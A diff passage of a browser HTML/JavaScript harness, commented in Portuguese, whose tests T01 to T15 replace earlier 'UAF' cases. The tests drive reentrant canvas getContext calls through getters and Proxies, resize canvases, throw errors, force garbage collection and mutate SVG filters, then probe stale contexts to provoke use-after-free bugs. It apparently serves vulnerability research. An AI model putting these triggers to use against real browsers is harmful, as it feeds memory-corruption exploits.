+    catch (e) { log("  T06 2d EXC: " + e); }
+}
+         /* T07 — Outer 2D (desynchronized) + inner BR + transfer null + redim + throw */
+function t07() {
+    var canvas = makeCanvas(300, 150);
+    var inner = null;
+
+    var settings = makeReentrantSettings(function (prop) {
+        inner = canvas.getContext("bitmaprenderer");
+        log("  inner br: " + ctxName(inner));
+        try { inner.transferFromImageBitmap(null); log("  transfer(null) OK"); }
+        catch (e) { log("  transfer EXC: " + e); }
+        canvas.width = 400;
+        canvas.height = 200;
+        log("  redim -> " + canvas.width + "x" + canvas.height);
+        throw new Error("boom_T07");
+    });
+
+    try {
+        var outer = canvas.getContext("2d", settings);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+
+    log("  same=" + (inner === outer));
+    gc();
+    probeContext(inner, "T07 inner post-GC");
+    try { log("  T07 canvas br now=" + ctxName(canvas.getContext("bitmaprenderer"))); }
+    catch (e) { log("  T07 br EXC: " + e); }
+    try { log("  T07 canvas 2d now=" + ctxName(canvas.getContext("2d"))); }
+    catch (e) { log("  T07 2d EXC: " + e); }
+}
+         /* T08 — Reentrância aninhada: BR outer(alpha) -> 2D inner(desync) -> deeper BR/redim/throw */
+function t08() {
+    var filt = createSvgFilter(true);
+    var canvas = makeCanvas(300, 150);
+    var inner = null, deeper = null;
+
+    var settings = makeReentrantSettings(function (prop) {
+        log("  outer getter prop=" + prop);
+        var innerSettings = makeReentrantSettings(function (prop2) {
+            log("  nested getter prop=" + prop2);
+            deeper = canvas.getContext("bitmaprenderer");
+            log("  deeper br=" + ctxName(deeper));
+            try { deeper.transferFromImageBitmap(null); log("  deeper transfer(null) OK"); }
+            catch (e) { log("  deeper transfer EXC: " + e); }
+            canvas.width = 500;
+            canvas.height = 250;
+            log("  redim nested -> " + canvas.width + "x" + canvas.height);
+            throw new Error("nested_boom");
+        });
+        try {
+            inner = canvas.getContext("2d", innerSettings);
+            log("  inner 2d returned=" + ctxName(inner));
+        } catch (e) {
+            log("  inner getContext EXC: " + e);
+        }
+        if (inner) applyFilter(inner, filt, "T08", true);
+        throw new Error("outer_boom_T08");
+    });
+
+    try {
+        var outer = canvas.getContext("bitmaprenderer", settings);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+
+    gc();
+    filt.mutate();
+    filt.replaceChildren();
+    filt.mutate();
+    gc();
+    probeContext(inner, "T08 inner post-GC");
+    probeContext(deeper, "T08 deeper post-GC");
+}
+
+/* T09 — Proxy WebIDL: descobre membros consultados + reentrância no 1º */
+function t09() {
+    log("-- Descoberta de dicionário (sem throw) --");
+    if (typeof Proxy !== "function") {
+        log("  Proxy indisponível");
+        return;
+    }
+    function discover(type) {
+        var seen = [];
+        var p = new Proxy({}, {
+            get: function (t, prop) {
+                if (typeof prop === "symbol") return undefined;
+                var s = String(prop);
+                seen.push(s);
+                if (s === "alpha" || s === "desynchronized" || s === "willReadFrequently")
+                    return true;
+                if (s === "colorSpace") return "srgb";
+                return true;
+            }
+        });
+        var c = makeCanvas(50, 50);
+        try { c.getContext(type, p); } catch (e) { log("  discover " + type + " EXC: " + e); }
+        log("  " + type + " membros consultados (" + seen.length + "): " + seen.join(", "));
+    }
+    discover("2d");
+    discover("bitmaprenderer");
+
+    log("-- Reentrância via Proxy (BR outer) --");
+    var filt = createSvgFilter(true);
+    var canvas = makeCanvas(300, 150);
+    var inner = null;
+    var ps = makeProxySettings(function (p) {
+        inner = canvas.getContext("2d");
+        log("  [proxy BR] inner 2d=" + ctxName(inner));
+        applyFilter(inner, filt, "T09-BR", true);
+        canvas.width = 400;
+        log("  redim=" + canvas.width);
+    }, true);
+
+    try {
+        var outer = canvas.getContext("bitmaprenderer", ps.proxy);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+    log("  BR vistos: " + ps.seen.join(", "));
+
+    gc();
+    filt.mutate();
+    filt.replaceChildren();
+    filt.mutate();
+    gc();
+    probeContext(inner, "T09 inner post-GC");
+
+    log("-- Reentrância via Proxy (2D outer) --");
+    var filt2 = createSvgFilter(true);
+    var canvas2 = makeCanvas(300, 150);
+    var inner2 = null, br2 = null;
+    var ps2 = makeProxySettings(function (p) {
+        br2 = canvas2.getContext("bitmaprenderer");
+        log("  [proxy 2D] inner br=" + ctxName(br2));
+        try { br2.transferFromImageBitmap(null); } catch (e) { }
+        canvas2.height = 200;
+        log("  redim=" + canvas2.height);
+    }, true);
+
+    try {
+        var outer2 = canvas2.getContext("2d", ps2.proxy);
+        log("  outer2=" + ctxName(outer2));
+    } catch (e) { log("  outer2 EXC: " + e); }
+    log("  2D vistos: " + ps2.seen.join(", "));
+
+    gc();
+    filt2.mutate();
+    filt2.replaceChildren();
+    gc();
+    probeContext(br2, "T09 br2 post-GC");
+}
+         /* T10 — BR inner + transferFromImageBitmap(premade) + outer 2D(desync) throw/redim */
+function t10() {
+    var canvas = makeCanvas(300, 150);
+    var inner = null;
+
+    var settings = makeReentrantSettings(function (prop) {
+        inner = canvas.getContext("bitmaprenderer");
+        log("  inner br=" + ctxName(inner));
+        try {
+            inner.transferFromImageBitmap(premadeBitmap);
+            log("  transfer(premadeBitmap) OK bitmap=" +
+                (premadeBitmap ? premadeBitmap.constructor.name : "null"));
+        } catch (e) { log("  transfer EXC: " + e); }
+        canvas.width = 400;
+        canvas.height = 200;
+        log("  redim=" + canvas.width + "x" + canvas.height);
+        throw new Error("boom_T10");
+    });
+
+    try {
+        var outer = canvas.getContext("2d", settings);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+
+    gc();
+    probeContext(inner, "T10 inner post-GC");
+}
+
+/* T11 — Pattern(canvas) + redim 0x0 + throw -> BR outer + uso do pattern pós-GC */
+function t11() {
+    var canvas = makeCanvas(300, 150);
+    var inner = null;
+    var pattern = null;
+
+    var settings = makeReentrantSettings(function (prop) {
+        inner = canvas.getContext("2d");
+        log("  inner 2d=" + ctxName(inner));
+        if (inner) {
+            try {
+                inner.fillStyle = "red";
+                inner.fillRect(0, 0, 50, 50);
+                pattern = inner.createPattern(canvas, "repeat");
+                log("  pattern=" + (pattern ? pattern.constructor.name : "null"));
+                if (pattern) {
+                    inner.fillStyle = pattern;
+                    inner.fillRect(0, 0, 80, 80);
+                }
+            } catch (e) { log("  setup EXC: " + e); }
+        }
+        canvas.width = 0;
+        canvas.height = 0;
+        log("  redim 0x0 -> " + canvas.width + "x" + canvas.height);
+        throw new Error("boom_T11");
+    });
+
+    try {
+        var outer = canvas.getContext("bitmaprenderer", settings);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+
+    gc();
+    canvas.width = 300;
+    canvas.height = 150;
+    gc();
+
+    try {
+        if (inner && pattern) {
+            inner.fillStyle = pattern;
+            inner.fillRect(0, 0, 60, 60);
+            log("  T11 stale pattern fill OK");
+            var img = inner.getImageData(0, 0, 1, 1);
+            log("  T11 px=" + img.data[0] + "," + img.data[1] + "," +
+                img.data[2] + "," + img.data[3]);
+        }
+    } catch (e) { log("  T11 pattern use EXC: " + e); }
+    probeContext(inner, "T11 inner post-GC");
+}
+
+/* T12 — Stress 20x: 2D + filter + redim + throw -> BR outer; metade drop refs */
+function t12() {
+    var filters = [];
+    var survivors = [];
+    var droppedCount = 0;
+
+    for (var i = 0; i < 20; i++) {
+        (function (idx) {
+            var filt = createSvgFilter(true);
+            filters.push(filt);
+            var keepRefs = (idx % 2 === 0);
+            var canvasRef = null, innerRef = null;
+
+            (function () {
+                var canvas = makeCanvas(120, 80);
+                var inner = null;
+                var settings = makeReentrantSettings(function (prop) {
+                    inner = canvas.getContext("2d");
+                    if (inner && typeof inner.filter !== "undefined") {
+                        try {
+                            inner.save();
+                            inner.filter = "url(#" + filt.id + ")";
+                            inner.fillStyle = "red";
+                            inner.fillRect(0, 0, 20, 20);
+                        } catch (e) { }
+                    }
+                    canvas.width = 160;
+                    throw new Error("stress_" + idx);
+                });
+                try { canvas.getContext("bitmaprenderer", settings); }
+                catch (e) { }
+                if (keepRefs) {
+                    canvasRef = canvas;
+                    innerRef = inner;
+                }
+            })();
+
+            if (keepRefs) {
+                survivors.push({ canvas: canvasRef, inner: innerRef, filt: filt, idx: idx });
+            } else {
+                droppedCount++;
+            }
+        })(i);
+    }
+
+    log("  20 ciclos: survivors=" + survivors.length + " dropped=" + droppedCount);
+    gc();
+    log("  mutando todos os " + filters.length + " filtros...");
+    for (var k = 0; k < filters.length; k++) {
+        filters[k].mutate();
+        filters[k].replaceChildren();
+        filters[k].mutate();
+    }
+    gc();
+
+    for (var s = 0; s < survivors.length; s++) {
+        probeContext(survivors[s].inner, "T12 survivor[" + survivors[s].idx + "]");
+    }
+
+    setTimeout(function () {
+        log("  [T12 async] gc + mutate all");
+        gc();
+        for (var k2 = 0; k2 < filters.length; k2++) {
+            filters[k2].mutate();
+        }
+        log("  [T12 async] done");
+    }, 150);
+}
+/* T13 — DropRef + FinalizationRegistry + detach/attach SVG pós-GC */
+function t13() {
+    var filt = createSvgFilter(true);
+    var collected = [];
+    var fr = null;
+    if (typeof FinalizationRegistry === "function") {
+        try {
+            fr = new FinalizationRegistry(function (held) {
+                collected.push(held);
+                log("  [T13 FR] coletado: " + held);
+            });
+        } catch (e) { log("  FR EXC: " + e); }
+    }
+
+    (function () {
+        var canvas = makeCanvas(300, 150);
+        var inner = null;
+        var settings = makeReentrantSettings(function (prop) {
+            inner = canvas.getContext("2d");
+            log("  inner 2d=" + ctxName(inner));
+            applyFilter(inner, filt, "T13", true);
+            if (fr && inner) {
+                fr.register(inner, "T13-inner-ctx");
+                fr.register(canvas, "T13-canvas");
+            }
+            canvas.width = 400;
+            throw new Error("boom_T13");
+        });
+        try { canvas.getContext("bitmaprenderer", settings); }
+        catch (e) { log("  outer EXC: " + e); }
+    })();
+
+    log("  dropped refs; GC1");
+    gc();
+    log("  detach SVG + GC2");
+    filt.detach();
+    gc();
+    log("  reattach + mutate");
+    filt.attach();
+    filt.mutate();
+    filt.replaceChildren();
+    filt.mutate();
+
+    setTimeout(function () {
+        log("  [T13 async 1] gc + mutate + detach");
+        gc();
+        filt.mutate();
+        filt.detach();
+        gc();
+        log("  [T13 async 1] reattach + mutate");
+        filt.attach();
+        filt.mutate();
+        filt.replaceChildren();
+        filt.mutate();
+
+        setTimeout(function () {
+            log("  [T13 async 2] gc final");
+            gc();
+            filt.mutate();
+            log("  [T13 async 2] FR coletados=" + collected.join(","));
+        }, 300);
+    }, 80);
+}
+
+/* T14 — ResizeObserver/MutationObserver + DOM remove/redim na reentrância + async */
+function t14() {
+    var filt = createSvgFilter(true);
+    var canvas = makeCanvas(300, 150);
+    document.body.appendChild(canvas);
+    var inner = null;
+    var ro = null, mo = null;
+
+    if (typeof ResizeObserver === "function") {
+        try {
+            ro = new ResizeObserver(function (entries) {
+                log("  [RO callback] n=" + entries.length +
+                    " canvas=" + canvas.width + "x" + canvas.height +
+                    " connected=" + !!canvas.parentNode);
+            });
+            ro.observe(canvas);
+            log("  ResizeObserver ativo");
+        } catch (e) { log("  RO EXC: " + e); }
+    } else {
+        log("  ResizeObserver indisponível");
+    }
+
+    if (typeof MutationObserver === "function") {
+        try {
+            mo = new MutationObserver(function (muts) {
+                log("  [MO callback] n=" + muts.length +
+                    " connected=" + !!canvas.parentNode);
+            });
+            mo.observe(document.body, { childList: true, attributes: true, subtree: true });
+            log("  MutationObserver ativo");
+        } catch (e) { log("  MO EXC: " + e); }
+    } else {
+        log("  MutationObserver indisponível");
+    }
+
+    var settings = makeReentrantSettings(function (prop) {
+        inner = canvas.getContext("2d");
+        log("  inner 2d=" + ctxName(inner));
+        applyFilter(inner, filt, "T14", true);
+        if (canvas.parentNode) canvas.parentNode.removeChild(canvas);
+        log("  canvas removido do DOM");
+        canvas.width = 400;
+        canvas.height = 200;
+        log("  redim=" + canvas.width + "x" + canvas.height);
+        throw new Error("boom_T14");
+    });
+
+    try {
+        var outer = canvas.getContext("bitmaprenderer", settings);
+        log("  outer=" + ctxName(outer));
+    } catch (e) { log("  outer EXC: " + e); }
+
+    gc();
+    filt.mutate();
+    filt.replaceChildren();
+    filt.mutate();
+
+    setTimeout(function () {
+        log("  [T14 async] gc + mutate + reattach canvas");
+        gc();
+        filt.mutate();
+        if (!canvas.parentNode) {
+            document.body.appendChild(canvas);
+            log("  canvas reanexado ao DOM");
+        }
+        canvas.width = 320;
+        filt.mutate();
+        gc();
+        probeContext(inner, "T14 inner post-async");
+        try {
+            if (ro) ro.disconnect();
+            if (mo) mo.disconnect();
+        } catch (e) { }
+        log("  [T14 async] done");
+    }, 150);
+}
+
+/* T15 — Um único SVG filter compartilhado por 2 contextos; 1 dropado; GC; mutar */
+function t15() {
+    var filt = createSvgFilter(true);
+    log("  filtro compartilhado id=" + filt.id);
+
+    // Contexto A: mantido vivo
+    var canvasA = makeCanvas(200, 100);
+    var innerA = canvasA.getContext("2d");
+    log("  innerA=" + ctxName(innerA));
+    applyFilter(innerA, filt, "T15-A", true);
+
+    // Contexto B: criado em reentrância, dropado após a função
+    (function () {
+        var canvasB = makeCanvas(200, 100);
+        var innerB = null;
+        var settings = makeReentrantSettings(function (prop) {
+            innerB = canvasB.getContext("2d");
+            log("  innerB=" + ctxName(innerB));
+            applyFilter(innerB, filt, "T15-B", true);
+            canvasB.width = 260;
+            throw new Error("boom_T15_B");
+        });
+        try { canvasB.getContext("bitmaprenderer", settings); }
+        catch (e) { log("  B outer EXC: " + e); }
+    })();
+
+    gc();
+    log("  mutando filtro compartilhado (A vivo, B dropado)...");
+    filt.mutate();
+    filt.replaceChildren();
+    filt.mutate();
+    gc();
+
+    probeContext(innerA, "T15 innerA post-GC");
+    filt.mutate();
+
+    setTimeout(function () {
+        log("  [T15 async] gc + mutate");
+        gc();
+        filt.mutate();
+        filt.replaceChildren();
+        filt.mutate();
+        probeContext(innerA, "T15 innerA post-async");
+    }, 150);
+}
+
+/* ---------------- Inspector de API ---------------- */
+function inspectApi() {
+    logEl.textContent = "";
+    log("=== API / BUILD INSPECTOR ===");
+    log("UA: " + navigator.userAgent);
+    log("platform: " + (navigator.platform || "?"));
+    log("dpr: " + window.devicePixelRatio + " screen: " + screen.width + "x" + screen.height);
+    var c = document.createElement("canvas");
+    log("2d: " + (!!c.getContext("2d")));
+    c = document.createElement("canvas");
+    log("bitmaprenderer: " + (!!c.getContext("bitmaprenderer")));
+    log("OffscreenCanvas: " + (typeof OffscreenCanvas));
+    log("WebGL: " + (typeof WebGLRenderingContext) + " WebGL2: " + (typeof WebGL2RenderingContext));
+    log("navigator.gpu: " + (navigator.gpu ? "yes" : "no"));
+    log("Proxy: " + (typeof Proxy) + " WeakRef: " + (typeof WeakRef) +
+        " FinalizationRegistry: " + (typeof FinalizationRegistry));
+    log("createImageBitmap: " + (typeof createImageBitmap));
+    log("ResizeObserver: " + (typeof ResizeObserver) +
+        " MutationObserver: " + (typeof MutationObserver));
+    var ctx2d = document.createElement("canvas").getContext("2d");
+    log("ctx2d.filter: " + (typeof ctx2d.filter) + " value=" + String(ctx2d.filter));
+    log("ctx2d.reset: " + (typeof ctx2d.reset));
+    var br = document.createElement("canvas").getContext("bitmaprenderer");
+    log("br.transferFromImageBitmap: " + (typeof br.transferFromImageBitmap));
+
+    // descobre membros do dicionário via Proxy
+    if (typeof Proxy === "function") {
+        ["2d", "bitmaprenderer"].forEach(function (type) {
+            var seen = [];
+            var p = new Proxy({}, {
+                get: function (t, prop) {
+                    if (typeof prop === "symbol") return undefined;
+                    var s = String(prop);
+                    seen.push(s);
+                    if (s === "alpha" || s === "desynchronized" || s === "willReadFrequently")
+                        return true;
+                    if (s === "colorSpace") return "srgb";
+                    return true;
+                }
+            });
+            var cc = document.createElement("canvas");
+            try { cc.getContext(type, p); } catch (e) { }
+            log("dict[" + type + "] (" + seen.length + "): " + seen.join(", "));
+        });
+    }
+    log("=== INSPECT END ===");
+}
+
+/* ---------------- runner ---------------- */
 
 var TESTS = [
-    ["UAF-1: 2d→br mismatch",    uaf1],
-    ["UAF-2: br→2d mismatch",    uaf2],
-    ["UAF-3: 2d+throw→2d",       uaf3],
-    ["UAF-4: 2d+throw→br",       uaf4],
-    ["UAF-5: br+throw→2d",       uaf5],
-    ["UAF-6: br+throw→br",       uaf6],
-    ["UAF-7: 2d+redim→br",       uaf7],
-    ["UAF-8: 2d+redim+throw→br", uaf8],
-    ["UAF-9: nested reentrance", uaf9],
-    ["UAF-10: multi getters",    uaf10],
-    ["UAF-11: stress 100x",      uaf11],
-    ["UAF-12: transfer+throw",   uaf12]
+    ["T01: DropRef 2D+filter→throw→GC→mutate", t01],
+    ["T02: 2D+filter+saveStack+redim+throw→BR", t02],
+    ["T03: 2D+filter+pattern+redim+throw→BR", t03],
+    ["T04: 2D+filter+redim(no throw)→BR", t04],
+    ["T05: 2D+filter+DOM remove+throw→BR", t05],
+    ["T06: 2D outer(desync)+2D inner+filter+throw", t06],
+    ["T07: 2D outer(desync)+BR inner+redim+throw", t07],
+    ["T08: Nested reentrance (BR↔2D)", t08],
+    ["T09: Proxy dictionary probe + reentrance", t09],
+    ["T10: BR inner+transfer(bitmap)+2D outer throw", t10],
+    ["T11: Pattern self redim 0x0+throw→BR", t11],
+    ["T12: Stress 20x filter+droprefs+mutate", t12],
+    ["T13: WeakRef/FinalRegistry async GC", t13],
+    ["T14: Resize/MutationObserver+DOM remove", t14],
+    ["T15: Shared SVG filter 2 contexts + drop", t15]
 ];
 
+function runTest(name, fn, clearLog) {
+    if (clearLog) logEl.textContent = "";
+    log("\n=== " + name + " ===");
+    log("Time: " + new Date().toISOString());
+    try { fn(); }
+    catch (e) { log("FATAL JS: " + (e && e.stack ? e.stack : e)); }
+    log("=== " + name + " SYNC END ===");
+}
+
 var container = document.getElementById("buttons");
+
 TESTS.forEach(function (t) {
     var b = document.createElement("button");
     b.textContent = t[0];
-    b.onclick = function () { runTest(t[0], t[1]); };
+    b.onclick = function () { runTest(t[0], t[1], true); };
     container.appendChild(b);
 });
+
+var brk = document.createElement("br");
+container.appendChild(brk);
+
+var inspectBtn = document.createElement("button");
+inspectBtn.textContent = "INSPECT API + DICTIONARY";
+inspectBtn.style.background = "#245";
+inspectBtn.onclick = function () { inspectApi(); };
+container.appendChild(inspectBtn);
+
+var runAllBtn = document.createElement("button");
+runAllBtn.textContent = "RUN ALL (sequential, 1s gap)";
+runAllBtn.style.background = "#352";
+var runAllIdx = 0;
+runAllBtn.onclick = function () {
+    logEl.textContent = "=== RUN ALL START ===\n";
+    runAllIdx = 0;
+    function step() {
+        if (runAllIdx >= TESTS.length) {
+            log("\n=== RUN ALL COMPLETE ===");
+            return;
+        }
+        var item = TESTS[runAllIdx++];
+        runTest(item[0], item[1], false);
+        setTimeout(step, 1000);
+    }
+    step();
+};
+container.appendChild(runAllBtn);
 
 var clearBtn = document.createElement("button");
 clearBtn.textContent = "Clear log";
@@ -432,3 +1246,4 @@ container.appendChild(clearBtn);
 </script>
 </body>
 </html>
+         
